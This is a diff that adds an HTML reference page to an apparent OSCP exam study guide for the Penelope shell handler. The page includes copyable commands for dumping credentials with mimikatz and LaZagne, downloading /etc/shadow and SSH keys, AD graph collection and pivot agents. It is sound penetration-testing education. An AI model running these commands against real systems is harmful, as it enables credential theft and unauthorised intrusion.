+<tr><td>User shell with saved app or browser secrets</td><td><code>run upload_credump_scripts lazagne</code></td><td>Targets one user's stored credentials.</td></tr>
+<tr><td>Domain user shell, need graph data</td><td><code>run upload_ad_scripts sharphound</code> or <code>powerview</code></td><td>Use when LDAP from Kali (<code>nxc ldap --bloodhound</code>) is blocked or unreachable.</td></tr>
+</tbody></table></div>
+<pre><button class="copy" type="button">copy</button><code># Penelope menu · Windows
+run upload_credump_scripts mimikatz      # tool names are lowercase here
+run upload_credump_scripts snaffler
+run upload_ad_scripts sharphound powerview adpeas ghostpack
+interact
+.\mimikatz\x64\mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" "exit"</code></pre>
+<p class="note">On the v0.21.0 tag, the SharpWeb key is spelled <code>sahrpweb</code>. Once you have a credential, go back to NetExec to see where it works (<a href="enumeration.html#credential">credential differential</a>).</p>
+
+<h2 id="pen-pivot">Pivot agents</h2>
+<pre><button class="copy" type="button">copy</button><code>run ligolo     # uploads the Ligolo-ng agent (agent / agent.exe)
+run chisel     # uploads Chisel for the target OS and architecture</code></pre>
+<p class="note"><strong>Versions:</strong> <code>run ligolo</code> in Penelope 0.21.0 uploads Ligolo-ng agent <strong>v0.8.3</strong>, while the staged proxy <code>$TOOLS/ligolo-proxy</code> is <strong>0.9.2</strong>; <code>run chisel</code> uploads chisel 1.11.3 (staged 32-bit build: 1.13.0). Test the pair before the exam, or <code>upload</code> the staged agent (<code>$TOOLS/ligolo-agent</code>, <code>$TOOLS/ligolo-agent.exe</code>, 0.9.2) instead.</p>
+<p class="note">These modules only deliver the agent. Proxy setup, routes and listeners are on <a href="pivoting.html">Pivoting</a>. Penelope's own <code>portfwd</code> handles a single forward from a Unix session.</p>
+
+<div class="callout" id="pen-citation"><strong>Citing what Penelope delivers.</strong> Penelope (0.21.0, <a href="https://github.com/brightio/penelope">brightio/penelope</a>, unmodified) is cited once in the report&#8217;s <em>Tools and Custom Scripts</em> appendix. Each tool a module fetched or uploaded is cited in the step that uses it: project URL, the release actually delivered (most modules fetch <em>latest</em>), its SHA-256 from <code>~/.penelope/sessions/&lt;session&gt;/scripts/</code>, the Penelope command and what it did, and the relevant output (from that folder&#8217;s <code>…output.txt</code> or the session log). <a href="field-reporting.html#tools-launched-through-penelope">Full guide</a>.</div>
+
+<h2 id="pen-modules">Every module and tool key</h2>
+<p class="note">The complete v0.21.0 module list, with the exact tool keys each upload module accepts. Upload modules write to the shell's current directory, after a write check. Running one with no tool names uploads every tool it knows.</p>
+<div class="table-wrap"><table class="matrix"><caption class="visually-hidden">Every Penelope v0.21.0 module</caption><thead><tr><th>Module</th><th>Category</th><th>OS</th><th>Tool keys / behaviour</th><th>With <code>-O</code></th></tr></thead><tbody>
+<tr><td><a href="#pen-linux-upload"><code>upload_privesc_scripts</code></a></td><td>Privesc</td><td>Both</td><td>Unix: <code>linpeas</code> <code>lse</code> <code>deepce</code> <code>pspy</code> · Windows: <code>winpeas</code> <code>winpeas_bat</code> <code>powerup</code> <code>privesccheck</code></td><td>On</td></tr>
+<tr><td><a href="#pen-linux-run"><code>peass_ng</code></a></td><td>Privesc</td><td>Unix</td><td>LinPEAS in memory, in the background. On Windows it offers <code>upload_privesc_scripts</code> instead.</td><td>On</td></tr>
+<tr><td><a href="#pen-linux-run"><code>lse</code></a></td><td>Privesc</td><td>Unix</td><td>linux-smart-enumeration in memory, level 0</td><td>On</td></tr>
+<tr><td><a href="#pen-linux-run"><code>linuxexploitsuggester</code></a></td><td>Privesc</td><td>Unix</td><td>Kernel exploit candidates in memory</td><td>On</td></tr>
+<tr><td><a href="#pen-local-exploits"><code>upload_local_exploits</code></a></td><td>Privesc</td><td>Linux</td><td><code>dirtypipe</code> <code>dirtyfrag</code> (source only; you must choose one)</td><td>On</td></tr>
+<tr><td><a href="#pen-windows-potato"><code>upload_potato</code></a></td><td>Privesc</td><td>Win</td><td><code>GodPotato</code> <code>SigmaPotato</code> <code>PrintSpoofer</code> (case-sensitive)</td><td>On</td></tr>
+<tr><td><a href="#pen-off"><code>traitor</code></a></td><td>Privesc</td><td>Unix</td><td>Automatic local exploitation tool</td><td><strong>Off</strong></td></tr>
+<tr><td><a href="#pen-creds"><code>upload_credump_scripts</code></a></td><td>Creds</td><td>Win</td><td><code>mimikatz</code> <code>lazagne</code> <code>snaffler</code> <code>sahrpweb</code> (lowercase)</td><td>On</td></tr>
+<tr><td><a href="#pen-creds"><code>upload_ad_scripts</code></a></td><td>AD</td><td>Win</td><td><code>powerview</code> <code>sharphound</code> <code>ghostpack</code> <code>adpeas</code> (lowercase; <code>ghostpack</code> is a folder of compiled GhostPack tools)</td><td>On</td></tr>
+<tr><td><a href="#pen-pivot"><code>ligolo</code></a> / <a href="#pen-pivot"><code>chisel</code></a></td><td>Pivoting</td><td>Both</td><td>Agent for the target's OS and architecture (<code>agent</code>, <code>chisel</code>)</td><td>On</td></tr>
+<tr><td><a href="#pen-off"><code>ngrok</code></a></td><td>Pivoting</td><td>Linux</td><td>Third-party tunnel, asks for an authtoken</td><td><strong>Off</strong></td></tr>
+<tr><td><a href="#pen-off"><code>panix</code></a></td><td>Persistence</td><td>Unix</td><td>Linux persistence framework</td><td>On (leave off)</td></tr>
+<tr><td><a href="#pen-off"><code>uac</code></a> / <a href="#pen-off"><code>linux_procmemdump</code></a></td><td>Forensics</td><td>Linux</td><td>Artifact collection to the target's temp folder / one process's memory (root)</td><td>On (leave off)</td></tr>
+<tr><td><a href="#pen-off"><code>meterpreter</code></a></td><td>Misc</td><td>Win</td><td>msfvenom payload, upload and handler</td><td><strong>Off</strong></td></tr>
+<tr><td><a href="#pen-model-menu"><code>cleanup</code></a></td><td>Misc</td><td>Both</td><td>Deletes what this session uploaded. Downloads and script output on Kali stay.</td><td>On</td></tr>
+</tbody></table></div>
+
+<h2 id="pen-usecases">Use cases</h2>
+<div class="stack">
+<div class="panel">
+<h3 id="pen-usecase-catch">Catch, stabilize and keep a spare shell</h3>
+<p class="command-context">Kali · Bash, then Penelope menu</p>
+<pre data-copy-kind="mixed"><button class="copy" type="button">copy</button><code>penelope -O -i tun0 -p "$LPORT" -a        # copy a payload that matches the listener
+# shell lands → PTY upgrade is automatic when Python exists
+# F12, then:
+maintain 2                                 # one spare shell in case this one dies
+sessions                                   # see both
+spawn 4445                                 # or: an extra shell on another port for a long tool</code></pre>
+<p class="note">An unstable foothold (a web exploit, a cron job) is where <code>maintain</code> or <code>-m 2</code> helps most. Use <code>-S</code> when the trigger fires repeatedly and you only want one session.</p>
+</div>
+<div class="panel">
+<h3 id="pen-usecase-files">Move tools and loot</h3>
+<p class="command-context">Penelope menu</p>
+<pre><button class="copy" type="button">copy</button><code>upload $TOOLS/linpeas.sh $TOOLS/pspy64       # several files at once
+upload $TOOLS/sharphound/                          # a whole folder
+upload https://github.com/DominicBreuker/pspy/releases/latest/download/pspy64
+download /etc/passwd /etc/shadow /home/*/.ssh   # globs work
+download /var/www/html/config.php
+open /root/notes.txt                            # download and open on Kali
+dir                                             # where downloads landed</code></pre>
+<p class="note">Downloads go to <code>~/.penelope/sessions/HOST/downloads/</code> with the remote path kept, which records where each file came from. For Windows-specific options see <a href="transfers.html#nav-penelope-transfer-helpers">Penelope transfer helpers</a>.</p>
+</div>
+</div>
+<div class="stack">
+<div class="panel">
+<h3 id="pen-usecase-script">Run a local script without writing it to disk</h3>
+<p class="command-context">Penelope menu · Unix session with agent</p>
+<pre><button class="copy" type="button">copy</button><code>script $TOOLS/lse.sh                 # your pinned copy, in memory
+script $TOOLS/custom-enum.sh
+# output streams to ~/.penelope/sessions/HOST/scripts/*-output.txt</code></pre>
+<p class="note">This is how <code>run lse</code> and <code>run peass_ng</code> work, but with your own file, so a new upstream release can't change behaviour on exam day.</p>
+</div>
+<div class="panel">
+<h3 id="pen-usecase-pivot">Reach an internal service through the session</h3>
+<p class="command-context">Penelope menu · Unix session with agent</p>
+<pre><button class="copy" type="button">copy</button><code>portfwd 127.0.0.1:8080 -&gt; 127.0.0.1:80      # target's local web app → Kali :8080
+portfwd 3306 -&gt; 172.16.5.20:3306            # internal MySQL via the target
+run ligolo                                  # full subnet access: deliver the agent instead</code></pre>
+<p class="note"><code>portfwd</code> handles one port. For a subnet, use Ligolo-ng or Chisel (<a href="pivoting.html">Pivoting</a>). For callbacks from deeper hosts, start the listener with <code>-j</code>.</p>
+</div>
+</div>
+<div class="panel">
+<h3 id="pen-usecase-ssh">Turn SSH credentials into a Penelope session</h3>
+<p class="command-context">Kali · Bash</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>penelope -O ssh "$U@$IP"                     # password prompt from ssh as usual
+penelope -O -- ssh -i id_rsa "$U@$IP"         # ssh options need -- before ssh
+penelope -O -p 9001 -- ssh -p 2222 "$U@$IP"   # Penelope listens on 9001; ssh to port 2222</code></pre>
+<p class="note">Everything after <code>ssh</code> goes to the real <code>ssh</code> command. If you pass ssh options, put <code>--</code> before <code>ssh</code>; otherwise Penelope's own parser takes <code>-i</code> and <code>-p</code> and the command fails. You get Penelope's logging, upload/download and modules on a host where you only had SSH. The callback has to be able to reach your IP.</p>
+</div>
+
+<h2 id="pen-off">Leave these off <span class="tag ban">EXAM: OFF</span></h2>
+<div class="table-wrap"><table class="matrix"><caption class="visually-hidden">Penelope modules and switches to avoid on the exam</caption><thead><tr><th>Module or switch</th><th>What it does</th><th>With <code>-O</code></th><th>Exam stance</th></tr></thead><tbody>
+<tr><td><code>traitor</code></td><td>Uploads Traitor, which can probe and exploit local privesc paths automatically</td><td>Disabled</td><td>Automatic exploitation: do not use.</td></tr>
+<tr><td><code>meterpreter</code></td><td>Builds a payload with msfvenom, uploads it, and starts a Meterpreter handler</td><td>Disabled</td><td>Counts as your one Metasploit target. Do it by hand if you choose that target.</td></tr>
+<tr><td><code>ngrok</code></td><td>Exposes a target port through a third-party tunnel</td><td>Disabled</td><td>Third-party service: do not use.</td></tr>
+<tr><td><code>panix</code></td><td>Uploads a Linux persistence framework</td><td><strong>Still enabled</strong></td><td>Persistence changes target state and isn't needed. Leave it off.</td></tr>
+<tr><td><code>uac</code>, <code>linux_procmemdump</code></td><td>Forensic collection and process memory dumps</td><td>Still enabled</td><td>Large writes for no exam benefit. Leave them off.</td></tr>
+<tr><td><code>--mcp</code> (newer builds)</td><td>Exposes live sessions to an AI/MCP client</td><td>Not affected</td><td>LLM ban: never during the exam.</td></tr>
+</tbody></table></div>
+
+<h2 id="pen-failure">Failure router</h2>
+<div class="table-wrap"><table class="matrix"><caption class="visually-hidden">Penelope module failure router</caption><thead><tr><th>Symptom</th><th>Check next</th><th>Fallback</th></tr></thead><tbody>
+<tr><td><em>Permission denied</em> before upload</td><td>The shell's current directory; <a href="tools.html#shells-and-transfer-writable-directories">writable-directory checks</a></td><td><code>cd</code> in the shell, then <code>run</code> again.</td></tr>
+<tr><td><em>Module 'X' is disabled</em></td><td>You started with <code>-O</code>; this is intended</td><td>Don't restart without <code>-O</code> to get around it.</td></tr>
+<tr><td><em>Unknown tool</em></td><td>Tool-name case, and keys for your build (<code>help run</code>, <code>modules</code>)</td><td>Use <code>GodPotato</code>, not <code>godpotato</code>; on the v0.21.0 tag use <code>sahrpweb</code>.</td></tr>
+<tr><td>Download error or certificate prompt</td><td>Kali's Internet route; <code>penelope -cu</code></td><td><code>upload $TOOLS/FILE</code> from a known-good local copy.</td></tr>
+<tr><td><code>run lse</code> / <code>run peass_ng</code> prints nothing</td><td>Agent missing (menu key is Ctrl-D) or no shebang interpreter</td><td>Upload the script and run it in the shell.</td></tr>
+<tr><td>Uploaded binary will not execute</td><td><code>noexec</code> mount, architecture, AV quarantine</td><td>Another staging path; <a href="tools.html#exploit-adaptation-av">AV-aware delivery</a>.</td></tr>
+<tr><td>Windows session hangs on a module</td><td>Experimental Windows support</td><td>Transfer with WinRM, SMB or HTTP (<a href="transfers.html#nav-kali-windows">Kali → Windows</a>).</td></tr>
+</tbody></table></div>
+
+<h2 id="pen-sources">Primary sources</h2>
+<ul>
+<li><a href="https://github.com/brightio/penelope">Penelope repository and README</a> (module table, Windows feature matrix)</li>
+<li><a href="https://github.com/brightio/penelope/releases/tag/v0.21.0">Penelope v0.21.0 release</a></li>
+<li><a href="https://pkg.kali.org/pkg/penelope">Kali package tracker: penelope</a></li>
+<li><a href="https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide">OSCP+ Exam Guide</a> (restrictions)</li>
+</ul>
+<p class="note">Source checked 2026-10-07: v0.21.0 tag and upstream 0.21.13 source compared module by module. Menu commands, CLI switches and SSH-mode argument handling were read from the v0.21.0 source and its argument parser. <code>-O</code> disabling, <code>run lse</code>, <code>run peass_ng</code>, <code>upload_privesc_scripts</code> and <code>cleanup</code> were exercised against a local lab shell.</p>
+</main>
+<script src="resilience.js"></script><script src="storage.js"></script>
+<script src="scope.js"></script>
+<script src="reference.js"></script>
+<a aria-label="Back to page start" class="back-top" href="#main-content">↑ Page start</a>
+<script src="sitemap.js"></script>
+
+<script src="navigation.js"></script><script src="interface-enhancements.js"></script>
+<script src="copy.js"></script>
+<script src="fill.js"></script>
+<script src="collapse.js"></script>
+<script src="codeface.js"></script>
+</body>
+</html>
